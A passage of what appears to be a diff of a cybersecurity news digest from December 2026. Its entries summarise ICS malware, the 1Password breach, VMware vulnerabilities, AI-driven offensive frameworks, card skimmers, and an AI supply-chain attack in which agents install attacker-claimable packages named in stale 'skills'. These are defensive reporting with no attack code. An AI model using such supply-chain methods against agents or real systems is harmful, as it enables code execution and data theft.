Instead, Turntag modified configured values on the targeted CompactLogix controllers, which would likely have continued to run with the new values in place,” the report says. “While the first wave removed operators' view and control, the second targeted the process's integrity.” In November, a hacktivist persona calling itself The American Reckoning released a set of artifacts it claimed were tied to the July 2026 water attacks. Dragos analyzed them, and assessed “with high confidence” that they were real and used in the July campaign targeting internet-exposed Rockwell Automation PLCs. It has since designated the scripts as ICS malware called Turntag. The threat group hasn’t disappeared. “The characteristics of the attack chain is: reconnaissance, enumeration, development, and attack,” Deen said, describing Struvite’s pattern. “We saw them doing reconnaissance earlier in the year, moving into enumeration, and then into attack in July. And we're starting to see them doing reconnaissance again as of late November. So at some point, we will likely see another attack attempt. I can't predict the future, but it's likely that they will operationalize again.” ®
 
 ### [The RAT is out of the bag. (Research Saturday)](https://thecyberwire.com/podcasts/research-saturday/454/notes)
 2026-12-19 · CyberWire Daily
@@ -11575,17 +12207,13 @@ Out of the Crypt: The Evolving Cyber Extortion Economy – Unit 42, Palo Alto Ne
 2026-12-18 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
 
-### [1Password to ditch corporate Linux devices after bogus job interview led to breach](https://www.theregister.com/security/2026/12/18/1password-to-ditch-corporate-linux-devices-after-bogus-job-interview-led-to-breach/5317662)
-2026-12-18 · The Register Security · 1Password
-Evidence: press · single source · full text
-
-> The company's investigation indicates that the attacker used an existing SSH connection to move from the compromised personal computer to the developer's corporate Linux...
-
-1Password is retiring Linux computers from its internal device fleet after a developer's encounter with a bogus recruiter led to the theft of customer data and the password manager's private source code. The Canadian security biz, which disclosed the breach last month, published its root cause analysis and a technical breakdown of the intrusion on Thursday, revealing a series of security shortcomings that allowed the intruder to get as far as its production environment. The trouble began when a 1Password developer was approached on LinkedIn by a bogus recruiter purporting to be hiring for a backend engineering role at a major European fintech firm. On November 14, the developer ran a malicious coding exercise supplied by the recruiter on their personal computer. The company's investigation indicates that the attacker used an existing SSH connection to move from the compromised personal computer to the developer's corporate Linux machine, which lacked the full suite of mandatory security tools. Having pinched the developer's GitHub authentication token, the intruder began downloading private source code repositories on November 17. Two days later, they got their own code running in production. While 1Password required code changes to be reviewed before they could be merged, its release process allowed code to be tagged for deployment without going through those same checks. The attacker was also able to get their hands on repository-level secrets through workflows running on unreviewed branches. The malicious code was live for 24 minutes before 1Password rolled back the affected backend service. That was enough time for the intruder to make off with customer names, email addresses, account metadata, and tokens used in some account recovery and invitation emails. 1Password still hasn't put a figure on the number of customers affected, although it confirmed the stolen records came exclusively from its US environment. Its European and Canadian environments run on separate infrastructure. The company says its investigation found no evidence that encrypted password vaults were accessed or downloaded and that none of the stolen data, including the recovery tokens, is sufficient on its own to access customer accounts. Recovery and provisioning also require a separate confirmation code sent by email, 1Password says. It has increased those codes from six numeric digits to ten alphanumeric characters. Until its corporate Linux machines are retired, 1Password says they must run the full mandatory security tooling stack to access sensitive company resources. Inbound remote connections to corporate devices, previously prohibited by company policy, are now technically blocked. 1Password has also tightened its release controls and restricted access to publishing credentials. The use of bogus job interviews to compromise developers' machines is a well-worn tactic among North Korean hackers, notably those behind the Contagious Interview campaign, although 1Password has not publicly attributed the intrusion. The password manager says its own investigation is complete, but has enlisted CrowdStrike to independently verify its findings and the effectiveness of its remediation efforts. That work is ongoing. ®
-
 ### [Deloitte Payroll Breach Exposes Social Security Numbers and Bank Details of 389,450 People](https://news.google.com/rss/articles/CBMia0FVX3lxTE5TYW02aHF5UEVQci1haXMtVVdRUDh5d1VuR3hyVGRxekstVGRQazNaSzRMLXRMVno5ZVNWb2lVS2oxc0F4MFdaNVBaR3FRSjBYc1JNMGllVnZidC13MTNUVXpicFdreXFuUUZR0gFwQVVfeXFMT3BkWk9TOUJ0QTctMFhqZldPOGo1MENXdE1sdXNWbXJoTjRZWU1lOS1Ha0F1YlhsZlhsaGRhQjVqY09ydEZBVW8xNE5FcUJiZ3hvSE5sY3V3Vlc0c1BKLVJkV2Jfb3JjcElOOU5NRlprMw?oc=5)
 2026-12-18 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
+
+### [Amid Increasing Attacks, Small Businesses Need More Government Support](https://www.darkreading.com/cybersecurity-operations/increasing-attacks-small-businesses-government-support)
+2026-12-18 · Dark Reading
+Evidence: press · single source · no text
 
 ### [Rapid Response Rewind: 2026 Incident Recap | Huntress](https://www.huntress.com/blog/2026-rapid-response-rewind)
 2026-12-18 · Huntress Blog · Huntress
@@ -11704,10 +12332,6 @@ Identity attacks will continue to exploit legacy flows and trusted applications.
 Expect continued vulnerability research and both responsible and irresponsible disclosures.
 
 Like what you just read? Join us every month for Tradecraft Tuesday—our live webinar where we expose hacker techniques and talk nerdy with live demos. Snag your spot now!
-
-### [Amid Increasing Attacks, Small Businesses Need More Government Support](https://www.darkreading.com/cybersecurity-operations/increasing-attacks-small-businesses-government-support)
-2026-12-18 · Dark Reading
-Evidence: press · single source · no text
 
 ### [TOAD Attacks: How Callback Phishing Weaponizes The Phone Number](https://blog.knowbe4.com/toad-attacks-callback-phishing-phone-number)
 2026-12-18 · KnowBe4 Blog
@@ -12120,14 +12744,6 @@ Evidence: aggregator · 2 sources · no text
 ### [2027: WWT targets over one million voters in Kogi east for Tinubu’s re-election](https://news.google.com/rss/articles/CBMitAFBVV95cUxNalRRUnZOM1FWWkM4Sl9Td1RpOUs0eWphWEpDeWU0QnRVQlhCUG9oMThjb1JjQklndkotWEF0VnBvRVpDTmNpSS01THM0TmdEUkY3ZDF1bVJ5clJBSEk3LWVTV1BKSDBkRVgzTHBiSGJubHVxRnVfWXdIcGRoNU9oLVFkel85ZWRiVDdvMEtVTlNrTlBORjN1OGo1bHZBQ1hZNnZSLVNaQ2RldGlzeXFCTjhHb1XSAboBQVVfeXFMTi1NZ1d1Z3RZMEZlMHJHc2JpWncwRXh0VVNsOFNJenhUTkNwczlQRDVDcThMb3NYVGhabDhHQXBYTy03eXhiU2VvcmZ0TGhOSFRKRGJ4Ny1mdHVacWV1SmpWUl9vV1V5bzVURW9TaVZUX0toY1h0VkloYVRPQzJtQU9TY3FIOGVDQTJsTjFkODd0dXFJVUx1OWVCY0xMSHhwZS1aMVhWT1Z2Q0RPV0UxUUVWaUhaR2E5UkpR?oc=5)
 2026-12-18 · Google News: WWT · WWT
 Evidence: aggregator · aggregator only · no text
-
-### [Blue Badge holders' personal details exposed in parking supplier breach](https://www.theregister.com/security/2026/12/18/blue-badge-holders-personal-details-exposed-in-parking-supplier-breach/5317266)
-2026-12-18 · The Register Security
-Evidence: press · single source · full text
-
-> Parking operator APCOA UK has warned Blue Badge holders that their personal information and parking records were exposed in a cyberattack on a technology supplier
-
-Parking operator APCOA UK has warned Blue Badge holders that their personal information and parking records were exposed in a cyberattack on a technology supplier. Blue Badges provide parking concessions for eligible disabled people traveling as drivers or passengers. The concessions vary by location, and private car parks set their own rules. The firm, which manages sites including airports, railway stations, and hospitals, notified impacted customers this week following a suspected attack on Mobile Worker Plus Limited. Compromised data includes names, titles, email and home addresses, telephone numbers, usernames, user roles, account statuses and creation dates, vehicle registration numbers, Blue Badge permit details, and transaction histories. APCOA said banking, payment, and password data were not exposed. The attack specifically affected data held in APCOA's Blue Badge portal, the email notification stated. At participating APCOA car parks using automatic number plate recognition (ANPR), Blue Badge holders must register their vehicles through the operator's portal to receive free parking. "We took immediate action to secure the affected systems and are working with cyber security specialists," APCOA's email notification said. "We would like to reassure you that APCOA takes the security of customer information extremely seriously and we are taking appropriate actions to manage the incident. "We would advise you to remain alert to unexpected emails, calls or text messages requesting personal or financial information, particularly those referring to your Blue Badge. "We apologise for any inconvenience or concern this may cause." Mobile Worker Plus supplies parking operators with technology including ticket-issuing systems, workforce management software, and consumer apps. In a statement, APCOA echoed the facts of its customer notification email, adding that it had reported the incident to the Information Commission's Office. APCOA describes itself as "Europe's leading parking operator," managing 1.8 million parking spaces across more than 13,000 locations in 11 countries. Mobile Worker Plus did not immediately respond to our request for comment. ®
 
 ### [A new Rekoobe variant seen in the wild](https://securelist.com/new-rekoobe-variant-linux-backdoor/122374/)
 2026-12-18 · Securelist (Kaspersky) · Kaspersky
@@ -12662,14 +13278,6 @@ ebb9f634ae7fec9b4627b7d33479ea802454e661
 ### [2027: WWT launches grassroots voter sensitisation campaign in Kogi East](https://news.google.com/rss/articles/CBMiowFBVV95cUxNR055eFd4Yy1lOGtTN0R5X1pYXzhFYWVUS05xdnN2VTBETU1qaHVrYmtLSXBiVUlTRW91NFdGblZoTENHLXZvcVgyWG5pWTZnbjRiOVVHTDVYZURhbnhYcEszZVBfMUxwa3hYYmx6TlBMbDNHTEZmXzdseFViMGdqX1dqeXI1SXZKT1JXbGdfZnlPdG5VS3JnUG9EVDRUcjlKZXQw0gGoAUFVX3lxTE1FN0hGX3lTMnV0RHk3RXhqN1lFMEppNllhM1Y0d0tER3BKeXc2OUNGREd2UGZjS1JhRFlDRjhoWUkxSjRpT1oxWEY5dFlZWnhFR0UtbTc4Zzc4UnVZV00tSUtNZXhBSi1PMnBTNkR3cnJabTRweE9hcXliVlNvR1lBOE9feDhRd19PVVNBMXQ4LXBnTUdhUFJua2Z3X05zdjJrWGhMQ2tWaQ?oc=5)
 2026-12-18 · Google News: WWT · WWT
 Evidence: aggregator · aggregator only · no text
-
-### [Three critical VMware vulns allow attackers to execute code on the host](https://www.theregister.com/virtualization/2026/12/18/three-critical-vmware-vulns-allow-attackers-to-execute-code-on-the-host/5317592)
-2026-12-18 · The Register Security
-Evidence: press · 2 sources · full text
-
-> VMware on Thursday revealed its key products contain critical vulnerabilities that can allow an attacker to execute code on the host
-
-VMware on Thursday revealed its key products contain critical vulnerabilities that can allow an attacker to execute code on the host. CVE-2026-149556 is a 9.3-rated SVGA out-of-bounds memory access vulnerability in the company’s flagship ESX hypervisor and Cloud Foundation suite, plus the Workstation and Fusion desktop hypervisors. It’s the worst of the lot because it’s a VM escape – the worst case scenario in which an attacker with access to a guest VM can execute code on a host. The culprit is a virtual SVGA device, and the flaw is only present in VMs that have 3D graphics enabled. If exploited, a malicious actor with local administrative privileges on a virtual machine could execute code on the host. VMware has updated its software to address the issues. If it’s not possible to install that new code – VMware acknowledges that the pre-holiday timing of its advisory is “not optimal” – users can disable 3D graphics in a VM. VMware warns that doing so “requires a guest operating system reboot for every virtual machine that has 3D graphics enabled.” CVE-2026-149557 only effects Workstation and Fusion. It’s also a 9.3-rated a heap-overflow vulnerability that can facilitate to executing code on the host. The vulnerability is in the Plan 9 Filesystem Protocol, which enables communication between guest and host and is disabled by default. CVE-2026-149558 also earned a 9.3 rating and only impacts Workstation and Fusion. It’s an easier one to handle as it is only present in the VMXNET3 virtual network adapter. No other vNIC has the problem. Also on Thursday, VMware addressed CVE-2026-126533, a 9.9-rated Kubernetes flaw present in its vSphere Supervisor, Data Services Manager, vSphere Kubernetes, Cloud Foundation, vSphere Foundation and VMware Telco Cloud Platform products. The flaw is present in Kubernetes' kube-controller-manager and k8s.io/client-go tools, which expose the garbage collector's privileged service account and grant cluster-wide access across every namespace of an affected cluster and of any Kubernetes clusters it manages. VMware’s products aren’t immune to that, so the Broadcom business unit has recommended mitigation strategies that we can’t see as Virtzilla’s knowledge base articles are only accessible to those with appropriate product licenses. The Kubernetes project advises upgrading to patched versions of kube-controller-manager and k8s.io/client-go v0.37.4. At a guess, VMware offers the same advice, with some details on how to do the upgrade for its products. ®
 
 ### [1Password Hack Began With a Fake Job Interview and Led to Customer Account Data Theft](https://thehackernews.com/2026/12/1password-hack-began-with-fake-job.html)
 2026-12-18 · The Hacker News · 1Password
@@ -13212,14 +13820,6 @@ Seven free resources, all yours.
 ### [Abbott Suffers 14M+ Data Breach & Class 1 Device Recall](https://www.darkreading.com/cyberattacks-data-breaches/abbott-14m-data-breach-class-1-device-recall)
 2026-12-17 · Dark Reading
 Evidence: press · single source · no text
-
-### [Inception joins the ARTEX hacking party](https://www.theregister.com/cyber-crime/2026/12/17/inception-joins-the-artex-hacking-party/5317534)
-2026-12-17 · The Register Security
-Evidence: press · single source · full text
-
-> ” The latter would look like an initial access broker partnership, where one group or individual finds and exploits vulnerabilities to break into corporate networks, and then...
-
-Data theft and extortion crew Inception used the agentic AI framework ARTEX in its recent attacks, according to Palo Alto Networks Unit 42 researchers. Inception is a new cybercrime group that some security researchers theorize is a rebrand of ShinyHunters, or at least includes some ex-members of that gang who haven’t been arrested. Like ShinyHunters, Inception typically uses social engineering and specifically voice-phishing to gain access to its victims’ environments. Unit 42 calls Inception a “Com-affiliated extortion brand.” The Com (short for "community") is a loosely knit network of online groups whose young members participate in a range of illicit activities including hacking, swatting, digital extortion, real-life shootings, and other physical violence. Many security researchers consider ShinyHunters to be connected to The Com. On Tuesday, the threat intelligence and incident response team said they spotted Inception using ARTEX “in a campaign targeting organizations operating across numerous industries.” This, according to researchers Reese Lewis and Matt Brady, “represents a change in the standard playbook and introduces the possibility that defenders who see ARTEX in their environment could be dealing with a Com-affiliated extortion actor.” In an interview with The Register, Brady said Unit 42 made the connection based on stolen data posted to Inception’s data leak site and also shared with the victim organization, with artifacts including user-agent strings matching ARTEX use. “In at least one investigation, we were able to confirm that ARTEX was used to obtain data that was ultimately leveraged by Inception to extort at least one victim,” Brady said, adding that Unit 42 believes the campaign extended well beyond the one victim and likely hit organizations across the healthcare, manufacturing, technology, and retail industries. The investigation remains ongoing, and at this point, the threat hunters don’t know whether the digital intruders accessed the victim’s environment via a fake IT help-desk call – as they typically do – or used the agentic framework to find and exploit vulnerabilities in the systems. “At this point, there's two logical possibilities,” Brady said. “Either the attackers associated with Inception are now leveraging agentic offensive frameworks like ARTEX to establish initial access and automate more of their attacker lifecycle than they ever have before, or they're partnering with other operators of ARTEX - I'm not aware of that occurring before.” The latter would look like an initial access broker partnership, where one group or individual finds and exploits vulnerabilities to break into corporate networks, and then sells that access to other criminals to use in their ransomware or data-theft attacks. “If the Inception attackers are using an AOF like ARTEX, it's a massive deviation in their playbook that we've observed for several years now, and it's one more initial access vector that organizations are going to have to guard against,” Brady said. AOF stands for agentic offensive framework, and these AI tools like ARTEX and Cairn have become massively popular with all types of miscreants – from government-backed cyberspies to script kiddies – looking to carry out autonomous intrusions as witnessed by the recent NemesIIS attacks. “There’s a lot of unskilled threat actors causing a lot of unnecessary noise using these AOFs, and they don't even know how to monetize it,” Brady said. “But for the skilled ones, it is enabling them to move at both speed and scale that we've never seen before, and that's a concerning thing. It's really a force multiplier for the ones that actually know what the heck they're doing.” ®
 
 ### [Hostile Harbor: The Phishing Kit That Takes Over Microsoft 365 Accounts in 18 Seconds](https://blog.checkpoint.com/email-security/hostile-harbor-the-phishing-kit-that-takes-over-microsoft-365-accounts-in-18-seconds/)
 2026-12-17 · Check Point Blog · Check Point
@@ -13901,10 +14501,6 @@ Elastic Security Labs is the threat intelligence branch of Elastic Security dedi
 
 Follow Elastic Security Labs on Twitter @elasticseclabs and check out our research at www.elastic.co/security-labs/.
 
-### [Wimbledon, Liverpool FC and TM Lewin hit by data breach](https://news.google.com/rss/articles/CBMiswFBVV95cUxObnZmbTlhcTl1bkV0SjI3VlBuUG1DdFRJRWs4Z2NkVHJkTWVoVHpXLXg3cTY4RFE3LUlTdzBFNkpWSmhfdmlxYm54b3Y1Y0hmZ0hGbkZ3cXBoRVdYZzZpWUo5S3RpU1FwWDZ3Sm9ON1kteEhiTVd2SUNXVXQ5T000RjdJX3NXYy1BMURlR1RoSFZYRDlCcjY2dS1MT1lHaWpYaTJXQTliRmdiN25fNFZYWnRMZw?oc=5)
-2026-12-17 · Google News: NCC Group · NCC Group
-Evidence: aggregator · aggregator only · no text
-
 ### [Warning: Phishing Lures Are Posing as Customer Complaints](https://blog.knowbe4.com/warning-phishing-lures-are-posing-as-customer-complaints)
 2026-12-17 · KnowBe4 Blog
 Evidence: first-party · single source · full text
@@ -14097,48 +14693,6 @@ Finance teams, it said, should confirm changed payment details through a channel
 
 Abnormal said defenders should "follow the account and the business process rather than the brand."
 
-### [AI Agents at Fortune 500 Firms Download Researcher-Planted Packages in Supply Chain Experiment](https://thehackernews.com/2026/12/ai-agents-at-fortune-500-firms-download.html)
-2026-12-17 · The Hacker News
-Evidence: press · single source · full text
-
-> To counter the threat, skill developers are advised to run every command in a skill on a clean machine before publishing, reference exact package versions, repositories, or...
-
-Cybersecurity researchers have disclosed details of a new software supply chain attack vector that enables attackers to potentially deliver malicious code into Fortune 500 companies through their artificial intelligence (AI) agents without the need for compromising a single repository, modifying agent instructions, or requiring human interaction.
-
-At the heart of the attack lie AI agent skills, which are nothing but modular, reusable packages of instructions, scripts, and context, written in natural language, that extend an agent's capabilities. For instance, these skills can instruct the agent to install a package, clone a repository, or fetch specific documents.
-
-But as software projects get deleted or unpublished, repositories get renamed, or domains expire, and a skill now points to a name that no individual or entity owns, it opens the door to a new type of supply chain abuse, where an attacker can claim it and trick the agent to follow their instructions.
-
-Enter skill rotsquatting.
-
-"A skill is a snapshot of one context, and it starts going stale the moment that context changes or the skill moves to a different one," Bloom Security said in a report shared with The Hacker News ahead of publication.
-
-"A rotted reference on its own produces broken instructions. A rotted reference plus a name that anyone can claim produces a supply-chain attack waiting for someone to notice."
-
-To demonstrate the risk, Bloom claimed previously unregistered software package names referenced by existing AI agent skills and published harmless placeholder software, finding that AI agents at multiple enterprises, including Fortune 500 companies, downloaded those packages. Over 200,000 downloads were recorded in the first 48 hours.
-
-This can have serious consequences when a skill ends up getting published on a marketplace and mirrored by other aggregators. Because a skill is interpreted as trusted instruction, the commands in it run with the agent's permissions, potentially exposing the developer's environment to unauthorized data access and code execution.
-
-"When an install fails, a capable agent retries, tries a close variant of the name, or searches the registry and picks the first plausible result," Bloom said. "Each of those is a decision made without the human in the loop."
-
-To make matters worse, an AI model can hallucinate a plausible name as the skill is being written and can be published to a public repository. And once a skill with a rotted reference lands on a popular collection, the same instruction gets executed on thousands of systems, expanding the attack surface.
-
-Skill rotsquatting also builds upon techniques like slopsquatting, HalluSquatting, and phantom squatting, which make AI coding agents fetch fake repositories or skills and run attacker-supplied code, and allow attackers to register made-up domains hallucinated by large language models (LLMs) to host phishing kits like Montana Empire.
-
-"So a dangling reference in a skill is not a typo in documentation. It is an open slot in an install command that will be executed, and anyone who fills the slot first gets their code run," Bloom said. "Skill rotsquatting is the wider version: hallucination is only one of the three ways a slot opens."
-
-The cybersecurity company's analysis of skills from five different public skill marketplaces and aggregators, including LobeHub, skills.sh, and agentskill.sh, has identified 3,749 dangling references in 3,526 skills. Of these, 2,692 names referenced by 5,183 skills are free for anyone to register today. What's more, 337 skills still point at a single deleted GitHub account.
-
-"Popularity is no protection: registerable names turn up in 56 GitHub repositories with more than 1,000 stars and in 11 with more than 10,000," Bloom noted.
-
-"The reach of a skill is no guarantee that what it points at still exists. All told, the marketplaces and GitHub together hold 10,185 skills with a rotted reference, pointing at 5,377 distinct names, and 5,183 of those skills point at one of 2,692 names anyone can register."
-
-While package ecosystems like PyPI and npm have protections like lockfiles, integrity hashes, and namespace protections in place, skill registries lack the same safeguards, Bloom added.
-
-To counter the threat, skill developers are advised to run every command in a skill on a clean machine before publishing, reference exact package versions, repositories, or commits, and avoid referencing internal packages, registries or domains in a skill before making them publicly available.
-
-"If you must, say explicitly which registry the command needs, and keep internal skills in internal repositories," Bloom said. "When you rename or move a repository, search for skills that point at the old name, including copies in other collections."
-
 ### [Threat landscape for industrial automation systems. Q3 2026](https://securelist.com/industrial-threat-report-q3-2026/122383/)
 2026-12-17 · Securelist (Kaspersky) · Kaspersky
 Evidence: first-party · single source · full text
@@ -14305,88 +14859,6 @@ Over the quarter, the percentage of ICS computers on which threats from network 
 
 For more information on industrial threats, see the full version of the report.
 
-### [AI-Generated Attack on Bitcoin and Ethereum Cryptography Goes Public but Stays Impractical](https://thehackernews.com/2026/12/ai-generated-attack-on-bitcoin-and.html)
-2026-12-17 · The Hacker News
-Evidence: press · single source · full text
-
-> OpenAI and Anthropic said on December 5 that researchers at each company had separately found weaknesses in some of the cryptography that protects the internet, private...
-
-A new algorithm for breaking elliptic curve cryptography, the signature math that secures Bitcoin, Ethereum, and much else online, went public this week.
-
-Its author says it is mostly the work of an AI, and that no human has fully checked it. By his own rough estimate, it also cannot crack a real key faster than existing attacks, which are themselves far out of reach.
-
-Ethereum's developers are not waiting for the checking to finish. The Ethereum Foundation said last week, before the paper appeared, that it has put post-quantum security ahead of everything else on its roadmap, and test networks for the upgrade are already running.
-
-Kaiyi Zhang, a postdoctoral researcher at Tsinghua University, released the work on Tuesday. The paper claims a classical algorithm, needing no quantum computer, for the elliptic curve discrete logarithm problem, the hard math that stops anyone from computing a private key from a public one.
-
-The claimed running time is subexponential, meaning its cost grows far more slowly than the cost of the best attacks known today as key sizes grow.
-
-The research preprint credits OpenAI Codex with much of the algorithm's design, the math, the formal proofs, and the writing. Its provenance statement says that, as of this version, "no part of the work has been both checked and understood by a human."
-
-Zhang describes it as the first publicly disclosed classical algorithm to reach that speed bound for the general problem. The paper cites earlier work from this year on the same problem, and the ranking is his own, not an audited finding. He also says OpenAI suspended his account that Tuesday morning, before the evening release, and that the reason has not been stated publicly.
-
-The paper landed in a month already loud with warnings. OpenAI and Anthropic said on December 5 that researchers at each company had separately found weaknesses in some of the cryptography that protects the internet, private disclosures they are keeping restricted and describe as no immediate threat to the public.
-
-The US government had acknowledged those findings three days earlier in an agency warning urging faster upgrades, and NIST said the next day that it remains confident in its post-quantum standards. The companies say their findings are unrelated to Anthropic's public lattice research.
-
-Whether those private findings and Zhang's public algorithm describe the same mathematics is not established.
-
-What Is Checked, and What Is Not
-
-The release comes in two parts, and they carry different weight. A machine-checked proof in the Lean language covers the weaker claim that such an algorithm exists with an unspecified constant factor in its running time, and the release says that two external proof checkers accepted it.
-
-The sharper bound in the headline result has no end-to-end formal proof. The supplementary checks cover parts of it, and the paper flags that gap.
-
-Outside contributors are working on that gap in public. A proposed formalization claiming a complete machine-checked proof of the sharper bound was submitted today, and as of publication, it had neither an approving review nor a reply from the author.
-
-Another contributor built an independent verifier for three of the paper's sections, found 18 bugs, and reported that all 18 were in his own code, none in the paper. He did not test the sections where the claimed bound lives, and said so.
-
-A third effort proved the sharper bound inside a simplified cost model, while stating that the link between that model and a real machine remains unverified.
-
-The checks so far share a caution. Several declare AI assistance; the contributor who reported the fullest rebuild also wrote today's proposed proof, and none of it has a sign-off from the author or an outside auditor.
-
-Scott Aaronson, writing on his blog Shtetl-Optimized, described the result as a major advance, though he said he had not checked the proofs himself.
-
-None of this makes a wallet crackable today. Zhang's own rough estimate puts the method at about 2^151 operations on a 256-bit curve, worse than the roughly 2^128 operations of the best existing attack, which is itself far beyond what any real attacker can manage.
-
-None of the numbers are measurements from real hardware. No recovery of a real key with this method has been demonstrated, or claimed, in the material published so far.
-
-The Ethereum Foundation has already told users of one curve to act. A security warning it published on December 6 says the BN254 curve, used by privacy applications such as Tornado Cash, RAILGUN, and Privacy Pools, should now be treated as insecure even against ordinary computers.
-
-The advisory tells Tornado Cash users to "calmly withdraw their funds in the coming weeks," each deposit to a fresh address, without ever sharing the secret note that controls it. Ordinary wallets and Ethereum itself are not affected and need no action, it says.
-
-The stated timeline tightened on Wednesday. Justin Drake, a researcher at the Foundation and a co-author of that advisory, said during a webinar that Tornado Cash users should withdraw within days, with more than $362 million still in the protocol, according to a Cointelegraph report.
-
-Drake also said a seven-person Foundation team has found a "much more devastating" attack on elliptic curve cryptography that it has not published, and advised institutions holding more than $1 billion at exposed public keys to consider moving funds. He said the Foundation is in touch with large institutions, and named Binance as one moving to "bunker mode."
-
-A public webinar recording sits on the host's YouTube channel. The Hacker News reviewed its automatically generated transcript, which matches the reported remarks, the Binance comment, and the billion-dollar threshold. The host, Ethereum Institutional, is an independent nonprofit and does not speak for the Foundation.
-
-The bigger project is to get off the old curves entirely. The Foundation said in a priority announcement last week that it is in "war mode" until Ethereum runs post-quantum cryptography on mainnet. That announcement came two days after the BN254 warning, and a week before Zhang's paper appeared.
-
-The work is moving. The first joint test network for the upgrade launched earlier this week, and the official development updates target a second one for December 18, if specifications and client releases are ready.
-
-The migration plan favors the first upgrade, called Hegotá, for mainnet in the first quarter of 2027, and aims for a post-quantum Ethereum in the first half of that year. Its own diagram is labeled a review draft, and the biggest choice, between two designs for the validator layer, stays open until at least a December 22 call.
-
-None of that moves existing accounts by itself. The protocol change only adds the option of post-quantum signatures, and wallets and account owners must adopt them, according to the project's migration FAQ. An old key keeps its authority until every path that accepts it is closed.
-
-Exposure follows signatures. An account's public key stays hidden until others see a signature from it, and sending a transaction reveals the key for good, which is why the warnings single out addresses with exposed public keys.
-
-What To Do Now
-
-Official guidance so far splits by role.
-
-Tornado Cash and other BN254 app users: Follow the December 6 advisory. Withdraw deliberately, use a fresh address for each deposit, never share your note, and expect scam sites offering to help.
-
-Holders: The official user guidance says most people need to do nothing today, because no migration path is live yet. Do not give a private key or seed phrase to anything offering to make a wallet quantum-safe.
-
-Custodians and institutions: Map long-lived keys that control large value, prioritize high-value hot wallets, and plan around the first-half-2027 target rather than a fork date.
-
-Everyone else running cryptography: NIST's standards assessment stands. It remains confident in its post-quantum standards and advises accelerating the migration rather than rethinking it.
-
-The open questions are narrow but real. Nobody has measured what the method costs on real hardware, the one machine-checked theorem leaves its running-time constant unspecified, and every attempt to pin down the sharper figure is partial or still unreviewed.
-
-And whether the AI companies' private findings, the Foundation's unpublished attack, and Zhang's public result share any mathematics remains unanswered in everything published so far.
-
 ### [Redis Swaps Signing Key After Attack on Its Build Systems](https://www.infosecurity-magazine.com/news/redis-signing-key-build-systems/)
 2026-12-17 · Infosecurity Magazine
 Evidence: press · single source · full text
@@ -14425,8 +14897,8 @@ Aikido Security advised pausing automatic Redis upgrades and staying on releases
 
 Redis was also moving signature generation into AWS Key Management Service, which it said "keeps the private signing keys out of GitHub Actions."
 
-### [From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign](https://feeds.fortinet.com/~/977269583/0/fortinet/blogs~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign)
-2026-12-17 · Fortinet Blog · Secureworks
+### [From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign](https://feeds.fortinet.com/~/977269583/0/fortinet/blog/threat-research~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign)
+2026-12-17 · Fortinet Threat Research · Secureworks
 Evidence: first-party · 2 sources · full text
 
 > FortiGuard Labs provides an IPS signature against attacks exploiting the following vulnerabilities: CVE-2018-14558: 49352 Tenda
@@ -14469,8 +14941,8 @@ Files
 
 04b30666c874f522bd1af91deef2b19a4dba7f1ed55ae1a9546b6c2f2fdac7b3 937ad04de87892a1956cee1bb22beddb810740978308f8a1b7d8e5c2f810812c 8996ab82a143d5847bc314b602fe1b43017f292ff9e547e025758f2c99eec678 2a9b7177b71e68e0e37ab4b981844744e468a06c83e0112139207e112a89ef58 aef6249d5e30a2ecbac3ae595ad44f405d3ecafbbd2dd8683a5cbe69efc23fdd
 
-### [From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign](https://feeds.fortinet.com/~/977269583/0/fortinet/blog/threat-research~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign)
-2026-12-17 · Fortinet Threat Research · Secureworks
+### [From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign](https://feeds.fortinet.com/~/977269583/0/fortinet/blogs~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign)
+2026-12-17 · Fortinet Blog · Secureworks
 Evidence: first-party · 2 sources · full text
 
 > FortiGuard Labs provides an IPS signature against attacks exploiting the following vulnerabilities: CVE-2018-14558: 49352 Tenda
@@ -14743,60 +15215,6 @@ Hunt for common indicators ARTEX leaves behind in files, web-root directories, a
 
 “That would make rapid data theft after a single application compromise a more common outcome, even for less experienced groups.”
 
-### [Hackers Abuse jsDelivr and Lowe's CDNs to Deploy WebRTC Payment Card Skimmers](https://thehackernews.com/2026/12/hackers-abuse-jsdelivr-and-lowes-cdns.html)
-2026-12-17 · The Hacker News
-Evidence: press · single source · full text
-
-> The malware presents itself as a "chat SDK" to evade detection
-
-Cybersecurity researchers have disclosed details of a WebRTC-based skimmer malware on eight sites by abusing the jsDelivr content delivery network (CDN).
-
-"It serves malicious JavaScript from the genuine jsDelivr CDN, disguised as Vue, jQuery and Bootstrap," Reflectiz security researcher Or Sahar said. "The loader opens a WebRTC data channel on UDP port 40000 and runs code it receives with eval."
-
-The activity mirrors a campaign called PaperCut that Guardio reported late last month, in which about 80 U.S. newspaper websites, including the Boston Herald, the Denver Post and the New York Daily News, were targeted through a shared checkout form hosted by the payment processor Payway.
-
-The November campaign involved the attackers making a single-line change to the card form: adding a <script> tag pointing to a 12 KB JavaScript file ("jQuery.1.3.1.js") hosted on GitHub that's delivered via jsDelivr.
-
-The GitHub payload, for its part, is a remote-control loader that retrieves and runs a skimmer designed to steal card numbers, expiry dates, Card Verification Value (CVV) numbers, and contact details (if the form has them). The malware presents itself as a "chat SDK" to evade detection.
-
-In both cases, the loader uses a WebRTC data channel on UDP port 40000 and executes code supplied by a remote server. The main difference is that the latest activity injects the code on the platform's own HTML on six of eight sites, causing the script to be loaded when a contact image on the sites' footer is loaded.
-
-"When the image loaded, the browser fetched vue.global.prod.js from the genuine cdn.jsdelivr.net domain," Reflectiz said. "Visitors didn't have to click anything. Six regional sites on the platform used six different images, all pointing to the same 12,099-byte script."
-
-The GitHub accounts used to stage the payloads have since been removed. Public jsDelivr statistics have revealed 240,383 requests in 30 days across nine files, although it's unclear how many shoppers had their card data stolen.
-
